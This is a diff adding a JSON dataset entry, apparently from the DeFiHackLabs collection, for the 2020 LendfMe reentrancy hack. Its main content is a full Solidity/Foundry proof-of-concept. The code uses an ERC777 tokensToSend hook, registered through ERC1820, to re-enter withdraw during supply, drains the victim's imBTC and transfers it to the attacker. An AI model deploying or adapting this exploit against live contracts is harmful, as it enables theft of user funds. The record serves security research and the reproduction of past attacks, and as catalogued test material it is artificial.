@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20200401_lendfme",
+  "slug": "lendfme_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "LendfMe",
+  "attack_date": "2020-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LendfMe - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\nLendf.Me Reentry Exploit PoC\n\nSee https://peckshield.medium.com/uniswap-lendf-me-hacks-root-cause-and-loss-analysis-50f3263dcc09 for more detail\n\nExample tx - https://etherscan.io/tx/0xae7d664bdfcc54220df4f18d339005c6faf6e62c9ca79c56387bc0389274363b\n*/\n\ninterface IMoneyMarket {\n    function supply(address asset, uint256 amount) external returns (uint256);\n\n    function withdraw(address asset, uint256 requestedAmount) external returns (uint256);\n}\n\ncontract LendfMeExploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address bancorAddress = 0x5f58058C0eC971492166763c8C22632B583F667f;\n    address victim = 0x0eEe3E3828A45f7601D5F54bF49bB01d1A9dF5ea;\n    address attacker = 0xA9BF70A420d364e923C74448D9D817d3F2A77822;\n    IERC20 imBTC = IERC20(0x3212b29E33587A00FB1C83346f5dBFA69A458923);\n    IERC1820Registry internal erc1820 = IERC1820Registry(0x1820a4B7618BdE71Dce8cdc73aAB6C95905faD24);\n    bytes32 internal constant TOKENS_SENDER_INTERFACE_HASH =\n        0x29ddb589b1fb5fc7cf394961c1adf5f8c6454761adf795e67fe149f658abe895;\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 9_899_725);\n    }\n\n    function tokensToSend(\n        address, // operator\n        address, // from\n        address, // to\n        uint256 amount,\n        bytes calldata, // userData\n        bytes calldata // operatorData\n    ) external {\n        if (amount == 1) {\n            IMoneyMarket(victim).withdraw(address(imBTC), type(uint256).max);\n        }\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"[Before Attack]Victim imBTC Balance : \", (imBTC.balanceOf(victim)));\n        emit log_named_uint(\"[Before Attack]Attacker imBTC Balance : \", (imBTC.balanceOf(attacker)));\n\n        // prepare\n        imBTC.approve(victim, type(uint256).max);\n        erc1820.setInterfaceImplementer(address(this), TOKENS_SENDER_INTERFACE_HASH, address(this));\n\n        // move\n        cheats.startPrank(attacker);\n        imBTC.transfer(address(this), imBTC.balanceOf(attacker));\n        cheats.stopPrank();\n\n        // attack\n        uint256 this_balance = imBTC.balanceOf(address(this));\n        uint256 victim_balance = imBTC.balanceOf(victim);\n        if (this_balance > (victim_balance + 1)) {\n            this_balance = victim_balance + 1;\n        }\n        IMoneyMarket(victim).supply(address(imBTC), this_balance - 1);\n        IMoneyMarket(victim).supply(address(imBTC), 1);\n        IMoneyMarket(victim).withdraw(address(imBTC), type(uint256).max);\n\n        // transfer benefit back to the attacker\n        IERC20(imBTC).transfer(attacker, IERC20(imBTC).balanceOf(address(this)));\n\n        emit log_string(\"--------------------------------------------------------------\");\n        emit log_named_uint(\"[After Attack]Victim imBTC Balance : \", (imBTC.balanceOf(victim)));\n        emit log_named_uint(\"[After Attack]Attacker imBTC Balance : \", (imBTC.balanceOf(attacker)));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2020-04/LendfMe_exp.sol",
+    "is_unlisted": true
+  }
+}
